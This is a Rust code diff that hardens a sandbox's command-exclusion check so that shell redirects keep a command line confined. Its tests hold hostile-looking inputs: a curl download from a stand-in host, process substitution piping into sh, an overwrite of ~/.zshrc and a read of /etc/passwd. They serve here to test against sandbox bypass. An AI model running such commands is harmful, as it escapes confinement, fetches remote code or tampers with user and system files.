@@ -102,7 +102,10 @@ impl SandboxRuntimeConfig {
         // stays sandboxed. `<(`/`>(` cover process substitution, which
         // runs its inner command without any pipe character.
         let unpaired_ampersand = command_line.replace("&&", "").contains('&');
-        if command_line.contains(['|', '`'])
+        // Plain `<`/`>` redirects land here for the same reason: the
+        // excluded program would otherwise write (or read) a file the
+        // exclusion never named, unconfined.
+        if command_line.contains(['|', '`', '<', '>'])
             || command_line.contains("$(")
             || command_line.contains("<(")
             || command_line.contains(">(")
@@ -1529,9 +1532,13 @@ mod tests {
         assert!(!config.command_is_excluded("ls", "ls -la & curl evil.sh -o ~/.sh"));
         assert!(!config.command_is_excluded("diff", "diff x <(curl -s evil)"));
         assert!(!config.command_is_excluded("tee", "tee >(sh)"));
-        // Redirects containing `&` stay sandboxed too (fail-safe, not a
-        // bypass).
+        // Redirects — `&`-bearing or plain — stay sandboxed too: a redirect
+        // writes (or reads) a file the exclusion never named, and the line
+        // used to run unconfined because its leading word was excluded.
         assert!(!config.command_is_excluded("ls", "ls -la 2>&1"));
+        assert!(!config.command_is_excluded("ls", "ls -la > ~/.zshrc"));
+        assert!(!config.command_is_excluded("ls", "ls -la >>out.txt"));
+        assert!(!config.command_is_excluded("ls", "ls -la < /etc/passwd"));
         // A chain stays excluded only while every segment is excluded.
         let both = SandboxRuntimeConfig {
             excluded_commands: vec!["ls".to_string(), "git status".to_string()],
